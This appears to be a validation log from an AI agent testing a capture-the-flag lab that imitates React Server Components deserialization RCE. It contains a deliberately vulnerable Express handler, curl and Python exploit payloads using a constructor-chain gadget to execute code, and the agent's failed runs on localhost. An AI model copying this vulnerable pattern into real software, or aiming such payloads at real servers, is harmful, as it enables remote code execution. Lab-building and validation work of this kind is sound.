@@ -1,0 +1,623 @@
+
+â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+  VALIDATOR_AI SESSION STARTED
+  2026-05-03T11:17:41Z
+â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+
+â”€â”€ Step 1: list_files â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10"
+}
+Output: Contents of workspace\lab_10b60f10:
+DIR   __pycache__  (- bytes)
+FILE  app.py  (251 bytes)
+FILE  docker-compose.yml  (154 bytes)
+FILE  Dockerfile  (185 bytes)
+DIR   meta  (- bytes)
+FILE  package.json  (184 bytes)
+FILE  requirements.txt  (14 bytes)
+FILE  server.js  (2731 bytes)
+FILE  validator_ai_debug.log  (902 bytes)
+
+â”€â”€ Step 2: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/meta/blueprint.md"
+}
+Output: # Vulnerability: Pre-auth RCE via unsafe Flight-like deserialization (React2Shell-inspired)
+# Sink: server.js:68 (return fnFactory(code)();)
+
+## Quick Commands
+```bash
+curl -s -X POST "http://TARGET_URL/rsc/action" \
+  -H 'Content-Type: application/json' \
+  -H 'Next-Action: foo' \
+  --data '{"0":{"status":"resolved_model","reason":-1,"_response":{"_prefix":"return global.FLAG//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\"then\":\"$B\"}"},"1":"$@0"}'
+
+curl -s -X POST "http://TARGET_URL/rsc/action" \
+  -H 'Content-Type: application/json' \
+  -H 'Next-Action: foo' \
+  --data '{"0":{"status":"resolved_model","_response":{"_prefix":"console.log(global.FLAG)//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\"then\":\"$B\"}"},"1":"$@0"}'
+
+curl -i -s -X POST "http://TARGET_URL/rsc/action" \
+  -H 'Content-Type: application/json' \
+  --data '{}'
+```
+
+
+â”€â”€ Step 3: run_bash â”€â”€
+Args: {
+  "command": "curl -s -X POST \"http://localhost:3005/rsc/action\" -H 'Content-Type: application/json' -H 'Next-Action: foo' --data '{\"0\":{\"status\":\"resolved_model\",\"reason\":-1,\"_response\":{\"_prefix\":\"return global.FLAG//\",\"_formData\":{\"get\":\"$1:then:constructor\"}},\"then\":\"$1:then\",\"value\":\"{\\\"then\\\":\\\"$B\\\"}\"},\"1\":\"$@0\"}'"
+}
+Output: <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>
+
+
+â”€â”€ Step 4: run_bash â”€â”€
+Args: {
+  "command": "curl -s -X POST \"http://localhost:3005/rsc/action\" -H 'Content-Type: application/json' -H 'Next-Action: foo' --data '{\"0\":{\"status\":\"resolved_model\",\"_response\":{\"_prefix\":\"console.log(global.FLAG)//\",\"_formData\":{\"get\":\"$1:then:constructor\"}},\"then\":\"$1:then\",\"value\":\"{\\\"then\\\":\\\"$B\\\"}\"},\"1\":\"$@0\"}'"
+}
+Output: <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>
+
+
+â”€â”€ Step 5: run_bash â”€â”€
+Args: {
+  "command": "curl -i -s -X POST \"http://localhost:3005/rsc/action\" -H 'Content-Type: application/json' --data '{}'"
+}
+Output: HTTP/1.1 404 NOT FOUND
+Server: Werkzeug/3.1.8 Python/3.11.15
+Date: Sun, 03 May 2026 11:17:54 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 207
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>
+
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/server.js"
+}
+Output: const express = require('express');
+const app = express();
+app.use(express.json({ limit: '1mb' }));
+
+const FLAG = 'CTF{RCE_9270D7F8}';
+
+function makeChunk(obj) {
+  obj.then = function(resolve, reject) {
+    if (this.status === 'resolved_model') {
+      initializeModelChunk(this);
+      if (resolve) resolve(this.value);
+    }
+  };
+  return obj;
+}
+
+function parseRef(path, chunks) {
+  if (typeof path !== 'string' || !path.startsWith('$')) return path;
+
+  if (path.startsWith('$@')) {
+    const id = path.slice(2);
+    return chunks[id];
+  }
+
+  if (path === '$B') {
+    return { __blob__: true };
+  }
+
+  const parts = path.slice(1).split(':');
+  let cur = chunks[parts[0]];
+  for (let i = 1; i < parts.length; i++) {
+    if (cur == null) return cur;
+    cur = cur[parts[i]];
+  }
+  return cur;
+}
+
+function reviveModel(value, chunks) {
+  if (typeof value === 'string' && value.startsWith('$')) {
+    return parseRef(value, chunks);
+  }
+
+  if (Array.isArray(value)) {
+    for (let i = 0; i < value.length; i++) {
+      value[i] = reviveModel(value[i], chunks);
+    }
+    return value;
+  }
+
+  if (value && typeof value === 'object') {
+    for (const i in value) {
+      if (value.hasOwnProperty(i)) {
+        value[i] = reviveModel(value[i], chunks);
+      }
+    }
+    return value;
+  }
+
+  return value;
+}
+
+function initializeModelChunk(chunk) {
+  const rawModel = JSON.parse(chunk.value);
+  const revived = reviveModel(rawModel, global.__chunks);
+  if (revived && revived.then && revived.then.__blob__) {
+    const response = chunk._response;
+    const fnFactory = response._formData.get;
+    const code = response._prefix + '0';
+    return fnFactory(code)();
+  }
+  return revived;
+}
+
+app.post('/rsc/action', async (req, res) => {
+  try {
+    if (!req.headers['next-action']) {
+      return res.status(400).json({ error: 'missing Next-Action header' });
+    }
+
+    const userChunks = req.body;
+    const chunks = {};
+
+    for (const id of Object.keys(userChunks)) {
+      const c = userChunks[id];
+      if (c && typeof c === 'object' && !Array.isArray(c)) {
+        chunks[id] = makeChunk(c);
+      } else {
+        chunks[id] = c;
+      }
+    }
+
+    global.__chunks = chunks;
+
+    const entry = chunks['0'];
+    if (entry && typeof entry.then === 'function') {
+      await entry;
+    }
+
+    res.json({ ok: true, message: 'action processed' });
+  } catch (e) {
+    res.status(500).json({ error: e.message, stack: e.stack });
+  }
+});
+
+app.get('/', (req, res) => {
+  res.type('text').send('Mock RSC endpoint at POST /rsc/action');
+});
+
+app.listen(3005, () => {
+  global.FLAG = FLAG;
+  console.log('listening on 3005');
+});
+
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/app.py"
+}
+Output: from flask import Flask
+import os
+app = Flask(__name__)
+FLAG = os.environ.get('FLAG', 'CTF{flag_not_set}')
+
+@app.route('/')
+def index():
+    return '<h1>CTF Challenge</h1>'
+
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=3005)
+
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/package.json"
+}
+Output: {
+  "name": "lab_10b60f10",
+  "version": "1.0.0",
+  "main": "server.js",
+  "scripts": {
+    "start": "node server.js"
+  },
+  "dependencies": {
+    "express": "4.19.2"
+  }
+}
+
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/docker-compose.yml"
+}
+Output: services:
+  app:
+    build: .
+    ports:
+      - "3005:3005"
+    environment:
+      - FLAG=${FLAG:-CTF{flag_not_set}}
+    restart: unless-stopped
+
+
+â”€â”€ Step 7: run_bash â”€â”€
+Args: {
+  "command": "python3 - << 'PY'\nimport requests, json\nurl='http://localhost:3005/rsc/action'\nheaders={'Content-Type':'application/json','Next-Action':'foo'}\npayload={\n\"0\":{\n\"status\":\"resolved_model\",\n\"reason\":-1,\n\"_response\":{\"_prefix\":\"return global.FLAG//\",\"_formData\":{\"get\":\"$1:then:constructor\"}},\n\"then\":\"$1:then\",\n\"value\":\"{\\\"then\\\":\\\"$B\\\"}\"\n},\n\"1\":\"$@0\"\n}\nr=requests.post(url,headers=headers,data=json.dumps(payload))\nprint(r.status_co
+Output: 404
+<!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>
+
+
+
+â”€â”€ Step 8: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/validator_ai_debug.log"
+}
+Output: 
+â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+  VALIDATOR_AI SESSION STARTED
+  2026-05-03T11:17:41Z
+â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+
+â”€â”€ Step 1: list_files â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10"
+}
+Output: Contents of workspace\lab_10b60f10:
+DIR   __pycache__  (- bytes)
+FILE  app.py  (251 bytes)
+FILE  docker-compose.yml  (154 bytes)
+FILE  Dockerfile  (185 bytes)
+DIR   meta  (- bytes)
+FILE  package.json  (184 bytes)
+FILE  requirements.txt  (14 bytes)
+FILE  server.js  (2731 bytes)
+FILE  validator_ai_debug.log  (902 bytes)
+
+â”€â”€ Step 2: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/meta/blueprint.md"
+}
+Output: # Vulnerability: Pre-auth RCE via unsafe Flight-like deserialization (React2Shell-inspired)
+# Sink: server.js:68 (return fnFactory(code)();)
+
+## Quick Commands
+```bash
+curl -s -X POST "http://TARGET_URL/rsc/action" \
+  -H 'Content-Type: application/json' \
+  -H 'Next-Action: foo' \
+  --data '{"0":{"status":"resolved_model","reason":-1,"_response":{"_prefix":"return global.FLAG//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\"then\":\"$B\"}"},"1":"$@0"}'
+
+curl -s -X POST "http://TARGET_URL/rsc/action" \
+  -H 'Content-Type: application/json' \
+  -H 'Next-Action: foo' \
+  --data '{"0":{"status":"resolved_model","_response":{"_prefix":"console.log(global.FLAG)//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\"then\":\"$B\"}"},"1":"$@0"}'
+
+curl -i -s -X POST "http://TARGET_URL/rsc/action" \
+  -H 'Content-Type: application/json' \
+  --data '{}'
+```
+
+
+â”€â”€ Step 3: run_bash â”€â”€
+Args: {
+  "command": "curl -s -X POST \"http://localhost:3005/rsc/action\" -H 'Content-Type: application/json' -H 'Next-Action: foo' 
+...[truncated 3960 chars]...
+en === 'function') {
+      await entry;
+    }
+
+    res.json({ ok: true, message: 'action processed' });
+  } catch (e) {
+    res.status(500).json({ error: e.message, stack: e.stack });
+  }
+});
+
+app.get('/', (req, res) => {
+  res.type('text').send('Mock RSC endpoint at POST /rsc/action');
+});
+
+app.listen(3005, () => {
+  global.FLAG = FLAG;
+  console.log('listening on 3005');
+});
+
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/app.py"
+}
+Output: from flask import Flask
+import os
+app = Flask(__name__)
+FLAG = os.environ.get('FLAG', 'CTF{flag_not_set}')
+
+@app.route('/')
+def index():
+    return '<h1>CTF Challenge</h1>'
+
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=3005)
+
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/package.json"
+}
+Output: {
+  "name": "lab_10b60f10",
+  "version": "1.0.0",
+  "main": "server.js",
+  "scripts": {
+    "start": "node server.js"
+  },
+  "dependencies": {
+    "express": "4.19.2"
+  }
+}
+
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/docker-compose.yml"
+}
+Output: services:
+  app:
+    build: .
+    ports:
+      - "3005:3005"
+    environment:
+      - FLAG=${FLAG:-CTF{flag_not_set}}
+    restart: unless-stopped
+
+
+â”€â”€ Step 7: run_bash â”€â”€
+Args: {
+  "command": "python3 - << 'PY'\nimport requests, json\nurl='http://localhost:3005/rsc/action'\nheaders={'Content-Type':'application/json','Next-Action':'foo'}\npayload={\n\"0\":{\n\"status\":\"resolved_model\",\n\"reason\":-1,\n\"_response\":{\"_prefix\":\"return global.FLAG//\",\"_formData\":{\"get\":\"$1:then:constructor\"}},\n\"then\":\"$1:then\",\n\"value\":\"{\\\"then\\\":\\\"$B\\\"}\"\n},\n\"1\":\"$@0\"\n}\nr=requests.post(url,headers=headers,data=json.dumps(payload))\nprint(r.status_co
+Output: 404
+<!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requested URL was not found on the server. If you entered the URL manually please check your 
+
+â”€â”€ DONE at step 9 â”€â”€
+VALIDATION_FAIL: Exploit path is present in source (`server.js` unsafe `fnFactory(code)()` via `/rsc/action`), but runtime service at `http://localhost:3005` is serving Flask (`Werkzeug` 404, no `/rsc/action` route), so the vulnerable Node app is not the process bound to the target URL/port. Fix: start/deploy the intended Node service (`npm start` / `server.js`) on port 3005 (or update task URL to correct host/port), then re-run with payload `{"0":{"status":"resolved_model","_response":{"_prefix":"return global.FLAG//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\"then\":\"$B\"}"},"1":"$@0"}` and `Next-Action` header to retrieve `CTF{RCE_9270D7F8}`.
+
+â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+  VALIDATOR_AI SESSION STARTED
+  2026-05-03T11:19:25Z
+â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+
+â”€â”€ Step 1: list_files â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10"
+}
+Output: Contents of workspace\lab_10b60f10:
+DIR   __pycache__  (- bytes)
+FILE  app.py  (251 bytes)
+FILE  docker-compose.yml  (136 bytes)
+FILE  Dockerfile  (163 bytes)
+DIR   meta  (- bytes)
+FILE  package.json  (184 bytes)
+FILE  requirements.txt  (14 bytes)
+FILE  server.js  (2874 bytes)
+FILE  validator_ai_debug.log  (15424 bytes)
+
+â”€â”€ Step 2: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/meta/blueprint.md"
+}
+Output: <!-- vuln_type: Pre-authentication RCE via unsafe Flight-like deserialization (React2Shell-inspired); sink: server.js:67 (fnFactory(code)()) -->
+
+## Quick Commands
+```bash
+curl -i http://TARGET_URL/healthz
+
+curl -s -X POST http://TARGET_URL/rsc/action \
+  -H 'Content-Type: application/json' \
+  -H 'Next-Action: foo' \
+  --data '{"0":{"status":"resolved_model","reason":-1,"_response":{"_prefix":"return global.FLAG//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\"then\":\"$B\"}"},"1":"$@0"}'
+
+curl -s -X POST http://TARGET_URL/rsc/action \
+  -H 'Content-Type: application/json' \
+  -H 'Next-Action: foo' \
+  --data '{"0":{"status":"resolved_model","reason":-1,"_response":{"_prefix":"console.log(global.FLAG)//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\"then\":\"$B\"}"},"1":"$@0"}'
+```
+
+â”€â”€ Step 3: run_bash â”€â”€
+Args: {
+  "command": "curl -i http://localhost:3005/healthz"
+}
+Output: HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 52
+ETag: W/"34-VO3bH+OqmgeUBaaS9FWFMHEq1w8"
+Date: Sun, 03 May 2026 11:19:30 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"up","service":"node-rsc-lab","port":3005}
+--- STDERR ---
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+
+  0      0   0      0   0      0      0      0                              0
+100     52 100     52   0      0   1251      0                              0
+100     52 100     52   0      0   1249      0                              0
+100     52 100     52   0      0   1247      0                              0
+
+
+â”€â”€ Step 4: run_bash â”€â”€
+Args: {
+  "command": "curl -s -X POST http://localhost:3005/rsc/action -H 'Content-Type: application/json' -H 'Next-Action: foo' --data '{\"0\":{\"status\":\"resolved_model\",\"reason\":-1,\"_response\":{\"_prefix\":\"return global.FLAG//\",\"_formData\":{\"get\":\"$1:then:constructor\"}},\"then\":\"$1:then\",\"value\":\"{\\\"then\\\":\\\"$B\\\"}\"},\"1\":\"$@0\"}'"
+}
+Output: {"error":"fnFactory is not a function","stack":"TypeError: fnFactory is not a function\n    at initializeModelChunk (/app/server.js:69:12)\n    at obj.then (/app/server.js:10:7)\n    at process.processTicksAndRejections (node:internal/process/task_queues:95:5)"}
+
+â”€â”€ Step 5: run_bash â”€â”€
+Args: {
+  "command": "curl -s -X POST http://localhost:3005/rsc/action -H 'Content-Type: application/json' -H 'Next-Action: foo' --data '{\"0\":{\"status\":\"resolved_model\",\"reason\":-1,\"_response\":{\"_prefix\":\"console.log(global.FLAG)//\",\"_formData\":{\"get\":\"$1:then:constructor\"}},\"then\":\"$1:then\",\"value\":\"{\\\"then\\\":\\\"$B\\\"}\"},\"1\":\"$@0\"}'"
+}
+Output: {"error":"fnFactory is not a function","stack":"TypeError: fnFactory is not a function\n    at initializeModelChunk (/app/server.js:69:12)\n    at obj.then (/app/server.js:10:7)\n    at process.processTicksAndRejections (node:internal/process/task_queues:95:5)"}
+
+â”€â”€ Step 6: read_file â”€â”€
+Args: {
+  "path": "workspace/lab_10b60f10/server.js"
+}
+Output: const express = require('express');
+const app = express();
+app.use(express.json({ limit: '1mb' }));
+
+const FLAG = 'CTF{RCE_9270D7F8}';
+
+function makeChunk(obj) {
+  obj.then = function(resolve, reject) {
+    if (this.status === 'resolved_model') {
+      initializeModelChunk(this);
+      if (resolve) resolve(this.value);
+    }
+  };
+  return obj;
+}
+
+function parseRef(path, chunks) {
+  if (typeof path !== 'string' || !path.startsWith('$')) return path;
+
+  if (path.startsWith('$@')) {
+    const id = path.slice(2);
+    return chunks[id];
+  }
+
+  if (path === '$B') {
+    return { __blob__: true };
+  }
+
+  const parts = path.slice(1).split(':');
+  let cur = chunks[parts[0]];
+  for (let i = 1; i < parts.length; i++) {
+    if (cur == null) return cur;
+    cur = cur[parts[i]];
+  }
+  return cur;
+}
+
+function reviveModel(value, chunks) {
+  if (typeof value === 'string' && value.startsWith('$')) {
+    return parseRef(value, chunks);
+  }
+
+  if (Array.isArray(value)) {
+    for (let i = 0; i < value.length; i++) {
+      value[i] = reviveModel(value[i], chunks);
+    }
+    return value;
+  }
+
+  if (value && typeof value === 'object') {
+    for (const i in value) {
+      if (value.hasOwnProperty(i)) {
+        value[i] = reviveModel(value[i], chunks);
+      }
+    }
+    return value;
+  }
+
+  return value;
+}
+
+function initializeModelChunk(chunk) {
+  const rawModel = JSON.parse(chunk.value);
+  const revived = reviveModel(rawModel, global.__chunks);
+  if (revived && revived.then && revived.then.__blob__) {
+    const response = chunk._response;
+    const fnFactory = response._formData.get;
+    const code = response._prefix + '0';
+    return fnFactory(code)();
+  }
+  return revived;
+}
+
+app.post('/rsc/action', async (req, res) => {
+  try {
+    if (!req.headers['next-action']) {
+      return res.status(400).json({ error: 'missing Next-Action header' });
+    }
+
+    const userChunks = req.body;
+    const chunks = {};
+
+    for (const id of Object.keys(userChunks)) {
+      const c = userChunks[id];
+      if (c && typeof c === 'object' && !Array.isArray(c)) {
+        chunks[id] = makeChunk(c);
+      } else {
+        chunks[id] = c;
+      }
+    }
+
+    global.__chunks = chunks;
+
+    const entry = chunks['0'];
+    if (entry && typeof entry.then === 'function') {
+      await entry;
+    }
+
+    res.json({ ok: true, message: 'action processed' });
+  } catch (e) {
+    res.status(500).json({ error: e.message, stack: e.stack });
+  }
+});
+
+app.get('/', (req, res) => {
+  res.type('text').send('Mock RSC endpoint at POST /rsc/action');
+});
+
+app.get('/healthz', (req, res) => {
+  res.status(200).json({ status: 'up', service: 'node-rsc-lab', port: 3005 });
+});
+
+app.listen(3005, '0.0.0.0', () => {
+  global.FLAG = FLAG;
+  console.log('listening on 0.0.0.0:3005');
+});
+
+
+â”€â”€ Step 7: run_bash â”€â”€
+Args: {
+  "command": "python3 - << 'PY'\nimport requests, json\nurl='http://localhost:3005/rsc/action'\npayload={\n  '0':{\n    'status':'resolved_model',\n    'reason':-1,\n    '_response':{\n      '_prefix':'return global.FLAG//',\n      '_formData':{'get':'$1:constructor:constructor'}\n    },\n    'then':'$1:constructor',\n    'value':'{\"then\":\"$B\"}'\n  },\n  '1':{}\n}\nr=requests.post(url,headers={'Content-Type':'application/json','Next-Action':'x'},json=payload)\nprint(r.status_code)\nprint(r
+Output: 500
+{"error":"fnFactory is not a function","stack":"TypeError: fnFactory is not a function\n    at initializeModelChunk (/app/server.js:69:12)\n    at obj.then (/app/server.js:10:7)\n    at process.processTicksAndRejections (node:internal/process/task_queues:95:5)"}
+
+
+â”€â”€ Step 8: run_bash â”€â”€
+Args: {
+  "command": "python3 - << 'PY'\nimport requests\nurl='http://localhost:3005/rsc/action'\npayload={\n  '0':{\n    'status':'resolved_model',\n    '_response':{'_prefix':'return global.FLAG//','_formData':{'get':'$1:then:constructor'}},\n    'then':'$1:then',\n    'value':'{\"then\":\"$B\"}'\n  },\n  '1':{'then':{'constructor':'$1:then:constructor:constructor'}}\n}\nr=requests.post(url,headers={'Next-Action':'x'},json=payload)\nprint(r.status_code)\nprint(r.text)\nPY"
+}
+Output: 500
+{"error":"fnFactory is not a function","stack":"TypeError: fnFactory is not a function\n    at initializeModelChunk (/app/server.js:69:12)\n    at obj.then (/app/server.js:10:7)\n    at process.processTicksAndRejections (node:internal/process/task_queues:95:5)"}
+
+
+â”€â”€ Step 9: run_bash â”€â”€
+Args: {
+  "command": "python3 - << 'PY'\nimport requests, json\nu='http://localhost:3005/rsc/action'\np={\n '0':{\n   'status':'resolved_model',\n   '_response':{'_prefix':'return global.FLAG//','_formData':{'get':'$2'}},\n   'value':'{\"then\":\"$B\"}'\n },\n '2':'$1:then:constructor:constructor',\n '1':{}\n}\nr=requests.post(u,headers={'Next-Action':'1'},json=p)\nprint(r.status_code)\nprint(r.text)\nPY"
+}
+Output: 500
+{"error":"fnFactory is not a function","stack":"TypeError: fnFactory is not a function\n    at initializeModelChunk (/app/server.js:69:12)\n    at obj.then (/app/server.js:10:7)\n    at process.processTicksAndRejections (node:internal/process/task_queues:95:5)"}
+
+
+â”€â”€ DONE at step 10 â”€â”€
+VALIDATION_FAIL: Exploit path is **not reachable as implemented**. Code review shows sink at `server.js:67-69` (`fnFactory(code)()`), but `fnFactory` is taken from `chunk._response._formData.get` **without any revival/parsing**, so attacker input can only supply JSON primitives/objects, never a callable function; repeated runtime attempts all returned `TypeError: fnFactory is not a function`. To make this lab solvable as intended, either (1) revive `_response` fields through `reviveModel` before use (so `$...` references can resolve to function gadgets), or (2) explicitly introduce a controllable function-construction bug (e.g., `const fnFactory = Function`/`eval`-adjacent flow) and then gate/fix it appropriately for the challenge design.
